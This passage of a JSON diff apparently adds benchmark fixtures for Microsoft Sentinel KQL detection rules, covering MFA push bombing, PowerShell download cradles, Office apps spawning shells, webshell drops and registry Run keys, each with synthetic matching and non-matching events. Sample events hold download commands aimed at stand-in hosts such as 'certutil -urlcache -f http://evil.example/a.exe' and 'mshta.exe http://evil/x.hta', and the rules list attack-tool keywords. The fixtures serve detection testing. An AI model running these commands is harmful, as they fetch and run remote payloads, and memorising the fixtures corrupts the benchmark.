+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.72",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "0",
+            "user": {
+              "name": "cfo@corp.example"
+            }
+          },
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400010000,
+            "timestamp": "2026-12-22T12:00:10Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-burst-6",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.72",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "0",
+            "user": {
+              "name": "cfo@corp.example"
+            }
+          }
+        ]
+      },
+      {
+        "label": "Single typo",
+        "events": [
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.72",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "50126",
+            "user": {
+              "name": "cfo@corp.example"
+            }
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "sentinel_06",
+    "vendor": "sentinel",
+    "format": "kql",
+    "category": "sentinel_signin_mfa",
+    "name": "Sentinel - Entra ID MFA Fatigue Push Bombing",
+    "description": "Benchmark fixture sentinel_06: Sentinel - Entra ID MFA Fatigue Push Bombing",
+    "severity": "high",
+    "rawRule": "SigninLogs\n| where ResultType in (\"50074\", \"500121\", \"50076\")\n| summarize MfaFailures = count() by UserPrincipalName\n| where MfaFailures >= 4",
+    "metadata": {},
+    "expectedClassUid": 3002,
+    "expectedMode": "scheduled",
+    "mitreTechniques": [
+      "T1621"
+    ],
+    "positiveEvents": [
+      {
+        "class_uid": 3002,
+        "category_uid": 3,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400000000,
+        "timestamp": "2026-12-22T12:00:00Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-burst-1",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "status_code": "500121",
+        "user": {
+          "name": "vp@corp.example"
+        }
+      },
+      {
+        "class_uid": 3002,
+        "category_uid": 3,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400002000,
+        "timestamp": "2026-12-22T12:00:02Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-burst-2",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "status_code": "500121",
+        "user": {
+          "name": "vp@corp.example"
+        }
+      },
+      {
+        "class_uid": 3002,
+        "category_uid": 3,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400004000,
+        "timestamp": "2026-12-22T12:00:04Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-burst-3",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "status_code": "500121",
+        "user": {
+          "name": "vp@corp.example"
+        }
+      },
+      {
+        "class_uid": 3002,
+        "category_uid": 3,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400006000,
+        "timestamp": "2026-12-22T12:00:06Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-burst-4",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "status_code": "500121",
+        "user": {
+          "name": "vp@corp.example"
+        }
+      }
+    ],
+    "negativeCases": [
+      {
+        "label": "Single MFA prompt",
+        "events": [
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "500121",
+            "user": {
+              "name": "vp@corp.example"
+            }
+          }
+        ]
+      },
+      {
+        "label": "Success ResultType 0",
+        "events": [
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-burst-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "0",
+            "user": {
+              "name": "vp@corp.example"
+            }
+          },
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400002000,
+            "timestamp": "2026-12-22T12:00:02Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-burst-2",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "0",
+            "user": {
+              "name": "vp@corp.example"
+            }
+          },
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400004000,
+            "timestamp": "2026-12-22T12:00:04Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-burst-3",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "0",
+            "user": {
+              "name": "vp@corp.example"
+            }
+          },
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400006000,
+            "timestamp": "2026-12-22T12:00:06Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-burst-4",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "0",
+            "user": {
+              "name": "vp@corp.example"
+            }
+          },
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400008000,
+            "timestamp": "2026-12-22T12:00:08Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-burst-5",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "0",
+            "user": {
+              "name": "vp@corp.example"
+            }
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "sentinel_07",
+    "vendor": "sentinel",
+    "format": "kql",
+    "category": "sentinel_signin_parse_json",
+    "name": "Sentinel - Entra ID Legacy Auth Sign-In with parse_json",
+    "description": "Benchmark fixture sentinel_07: Sentinel - Entra ID Legacy Auth Sign-In with parse_json",
+    "severity": "high",
+    "rawRule": "let bad_results = dynamic([\"50126\", \"50053\", \"50057\"]);\nSigninLogs\n| extend loc = parse_json(LocationDetails)\n| where ResultType in (bad_results)\n| where UserPrincipalName !endswith \"@service.local\"",
+    "metadata": {},
+    "expectedClassUid": 3002,
+    "expectedMode": "real-time",
+    "mitreTechniques": [
+      "T1078.004"
+    ],
+    "positiveEvents": [
+      {
+        "class_uid": 3002,
+        "category_uid": 3,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400000000,
+        "timestamp": "2026-12-22T12:00:00Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-evt-1",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "status_code": "50053",
+        "user": {
+          "name": "finance@corp.example"
+        }
+      }
+    ],
+    "negativeCases": [
+      {
+        "label": "Allowed service domain",
+        "events": [
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "50053",
+            "user": {
+              "name": "sync@service.local"
+            }
+          }
+        ]
+      },
+      {
+        "label": "Normal ResultType 0",
+        "events": [
+          {
+            "class_uid": 3002,
+            "category_uid": 3,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "status_code": "0",
+            "user": {
+              "name": "finance@corp.example"
+            }
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "sentinel_08",
+    "vendor": "sentinel",
+    "format": "kql",
+    "category": "sentinel_mde_has_any",
+    "name": "Sentinel MDE - PowerShell Encoded or Download Cradle via has_any",
+    "description": "Benchmark fixture sentinel_08: Sentinel MDE - PowerShell Encoded or Download Cradle via has_any",
+    "severity": "high",
+    "rawRule": "DeviceProcessEvents\n| where FileName =~ \"powershell.exe\"\n| where ProcessCommandLine has_any (\"-enc\", \"-encodedcommand\", \"FromBase64String\", \"DownloadString\")",
+    "metadata": {},
+    "expectedClassUid": 1007,
+    "expectedMode": "real-time",
+    "mitreTechniques": [
+      "T1059.001"
+    ],
+    "positiveEvents": [
+      {
+        "class_uid": 1007,
+        "category_uid": 1,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400000000,
+        "timestamp": "2026-12-22T12:00:00Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-evt-1",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "process": {
+          "name": "powershell.exe",
+          "cmd_line": "powershell.exe -NoP -encodedcommand SQBFAFgA"
+        }
+      }
+    ],
+    "negativeCases": [
+      {
+        "label": "Benign PowerShell command",
+        "events": [
+          {
+            "class_uid": 1007,
+            "category_uid": 1,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "process": {
+              "name": "powershell.exe",
+              "cmd_line": "powershell.exe Get-Process"
+            }
+          }
+        ]
+      },
+      {
+        "label": "Different binary",
+        "events": [
+          {
+            "class_uid": 1007,
+            "category_uid": 1,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "process": {
+              "name": "notepad.exe",
+              "cmd_line": "notepad.exe FromBase64String.txt"
+            }
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "sentinel_09",
+    "vendor": "sentinel",
+    "format": "kql",
+    "category": "sentinel_mde_regex",
+    "name": "Sentinel MDE - Suspicious Script Download via matches regex",
+    "description": "Benchmark fixture sentinel_09: Sentinel MDE - Suspicious Script Download via matches regex",
+    "severity": "high",
+    "rawRule": "DeviceProcessEvents\n| where FileName in~ (\"cmd.exe\", \"powershell.exe\")\n| where ProcessCommandLine matches regex @\"(?i)(certutil|bitsadmin|curl).*https?://\"",
+    "metadata": {},
+    "expectedClassUid": 1007,
+    "expectedMode": "real-time",
+    "mitreTechniques": [
+      "T1105"
+    ],
+    "positiveEvents": [
+      {
+        "class_uid": 1007,
+        "category_uid": 1,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400000000,
+        "timestamp": "2026-12-22T12:00:00Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-evt-1",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "process": {
+          "name": "cmd.exe",
+          "cmd_line": "cmd.exe /c certutil -urlcache -f http://evil.example/a.exe"
+        }
+      }
+    ],
+    "negativeCases": [
+      {
+        "label": "Benign cmd dir",
+        "events": [
+          {
+            "class_uid": 1007,
+            "category_uid": 1,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "process": {
+              "name": "cmd.exe",
+              "cmd_line": "cmd.exe /c dir C:\\Temp"
+            }
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "sentinel_10",
+    "vendor": "sentinel",
+    "format": "kql",
+    "category": "sentinel_mde_office",
+    "name": "Sentinel MDE - Office Process Spawning Shell",
+    "description": "Benchmark fixture sentinel_10: Sentinel MDE - Office Process Spawning Shell",
+    "severity": "high",
+    "rawRule": "DeviceProcessEvents\n| where InitiatingProcessFileName in~ (\"winword.exe\", \"excel.exe\", \"outlook.exe\")\n| where FileName in~ (\"powershell.exe\", \"cmd.exe\", \"mshta.exe\", \"wscript.exe\")",
+    "metadata": {},
+    "expectedClassUid": 1007,
+    "expectedMode": "real-time",
+    "mitreTechniques": [
+      "T1566.001"
+    ],
+    "positiveEvents": [
+      {
+        "class_uid": 1007,
+        "category_uid": 1,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400000000,
+        "timestamp": "2026-12-22T12:00:00Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-evt-1",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "process": {
+          "parent_process": {
+            "name": "excel.exe"
+          },
+          "name": "mshta.exe",
+          "cmd_line": "mshta.exe http://evil/x.hta"
+        }
+      }
+    ],
+    "negativeCases": [
+      {
+        "label": "Explorer spawning cmd",
+        "events": [
+          {
+            "class_uid": 1007,
+            "category_uid": 1,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "process": {
+              "parent_process": {
+                "name": "explorer.exe"
+              },
+              "name": "cmd.exe"
+            }
+          }
+        ]
+      },
+      {
+        "label": "Excel spawning splwow64",
+        "events": [
+          {
+            "class_uid": 1007,
+            "category_uid": 1,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "process": {
+              "parent_process": {
+                "name": "excel.exe"
+              },
+              "name": "splwow64.exe"
+            }
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "sentinel_11",
+    "vendor": "sentinel",
+    "format": "kql",
+    "category": "sentinel_mde_file",
+    "name": "Sentinel MDE - Webshell Drop in IIS Directory",
+    "description": "Benchmark fixture sentinel_11: Sentinel MDE - Webshell Drop in IIS Directory",
+    "severity": "high",
+    "rawRule": "DeviceFileEvents\n| where FolderPath contains \"inetpub\"\n| where FileName endswith \".aspx\" or FileName endswith \".ashx\"",
+    "metadata": {},
+    "expectedClassUid": 1001,
+    "expectedMode": "real-time",
+    "mitreTechniques": [
+      "T1505.003"
+    ],
+    "positiveEvents": [
+      {
+        "class_uid": 1001,
+        "category_uid": 1,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400000000,
+        "timestamp": "2026-12-22T12:00:00Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-evt-1",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "file": {
+          "path": "C:\\inetpub\\wwwroot\\shell.aspx",
+          "name": "shell.aspx"
+        }
+      }
+    ],
+    "negativeCases": [
+      {
+        "label": "Normal CSS file in inetpub",
+        "events": [
+          {
+            "class_uid": 1001,
+            "category_uid": 1,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "file": {
+              "path": "C:\\inetpub\\wwwroot\\site.css",
+              "name": "site.css"
+            }
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "sentinel_12",
+    "vendor": "sentinel",
+    "format": "kql",
+    "category": "sentinel_mde_reg",
+    "name": "Sentinel MDE - Registry Run Key Modification",
+    "description": "Benchmark fixture sentinel_12: Sentinel MDE - Registry Run Key Modification",
+    "severity": "high",
+    "rawRule": "DeviceRegistryEvents\n| where RegistryKey contains \"CurrentVersion\\Run\"\n| where InitiatingProcessFileName !in~ (\"msiexec.exe\", \"setup.exe\")",
+    "metadata": {},
+    "expectedClassUid": 201001,
+    "expectedMode": "real-time",
+    "mitreTechniques": [
+      "T1547.001"
+    ],
+    "positiveEvents": [
+      {
+        "class_uid": 201001,
+        "category_uid": 1,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400000000,
+        "timestamp": "2026-12-22T12:00:00Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-evt-1",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "reg_key": {
+          "path": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Malware"
+        },
+        "process": {
+          "parent_process": {
+            "name": "powershell.exe"
+          }
+        }
+      }
+    ],
+    "negativeCases": [
+      {
+        "label": "Legitimate msiexec installer",
+        "events": [
+          {
+            "class_uid": 201001,
+            "category_uid": 1,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "reg_key": {
+              "path": "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\App"
+            },
+            "process": {
+              "parent_process": {
+                "name": "msiexec.exe"
+              }
+            }
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "sentinel_13",
+    "vendor": "sentinel",
+    "format": "kql",
+    "category": "sentinel_auditlogs_role",
+    "name": "Sentinel - Entra ID Privileged Role Assignment",
+    "description": "Benchmark fixture sentinel_13: Sentinel - Entra ID Privileged Role Assignment",
+    "severity": "high",
+    "rawRule": "AuditLogs\n| where OperationName == \"Add member to role\"\n| where ResultType != \"failure\"",
+    "metadata": {},
+    "expectedClassUid": 6003,
+    "expectedMode": "real-time",
+    "mitreTechniques": [
+      "T1098.003"
+    ],
+    "positiveEvents": [
+      {
+        "class_uid": 6003,
+        "category_uid": 6,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400000000,
+        "timestamp": "2026-12-22T12:00:00Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-evt-1",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
+        },
+        "api": {
+          "operation": "Add member to role"
+        },
+        "status_code": "success"
+      }
+    ],
+    "negativeCases": [
+      {
+        "label": "Failed role assignment",
+        "events": [
+          {
+            "class_uid": 6003,
+            "category_uid": 6,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "api": {
+              "operation": "Add member to role"
+            },
+            "status_code": "failure"
+          }
+        ]
+      },
+      {
+        "label": "Unrelated AuditLog op",
+        "events": [
+          {
+            "class_uid": 6003,
+            "category_uid": 6,
+            "activity_id": 1,
+            "status_id": 1,
+            "severity_id": 2,
+            "time": 1766400000000,
+            "timestamp": "2026-12-22T12:00:00Z",
+            "metadata": {
+              "version": "1.10.0",
+              "uid": "bench-evt-1",
+              "product": {
+                "name": "bench-sensor",
+                "vendor_name": "nano"
+              }
+            },
+            "device": {
+              "hostname": "wks-fin-01.corp.example",
+              "ip": "10.10.1.25"
+            },
+            "src_endpoint": {
+              "ip": "198.51.100.23",
+              "port": 51234
+            },
+            "dst_endpoint": {
+              "ip": "203.0.113.88",
+              "port": 443
+            },
+            "api": {
+              "operation": "Update user"
+            },
+            "status_code": "success"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "sentinel_14",
+    "vendor": "sentinel",
+    "format": "kql",
+    "category": "sentinel_auditlogs_sp",
+    "name": "Sentinel - Entra ID Application or Service Principal Credential Added",
+    "description": "Benchmark fixture sentinel_14: Sentinel - Entra ID Application or Service Principal Credential Added",
+    "severity": "high",
+    "rawRule": "AuditLogs\n| where OperationName has_any (\"Add service principal credentials\", \"Update application - Certificates and secrets management\")",
+    "metadata": {},
+    "expectedClassUid": 6003,
+    "expectedMode": "real-time",
+    "mitreTechniques": [
+      "T1098.001"
+    ],
+    "positiveEvents": [
+      {
+        "class_uid": 6003,
+        "category_uid": 6,
+        "activity_id": 1,
+        "status_id": 1,
+        "severity_id": 2,
+        "time": 1766400000000,
+        "timestamp": "2026-12-22T12:00:00Z",
+        "metadata": {
+          "version": "1.10.0",
+          "uid": "bench-evt-1",
+          "product": {
+            "name": "bench-sensor",
+            "vendor_name": "nano"
+          }
+        },
+        "device": {
+          "hostname": "wks-fin-01.corp.example",
+          "ip": "10.10.1.25"
+        },
+        "src_endpoint": {
+          "ip": "198.51.100.23",
+          "port": 51234
+        },
+        "dst_endpoint": {
+          "ip": "203.0.113.88",
+          "port": 443
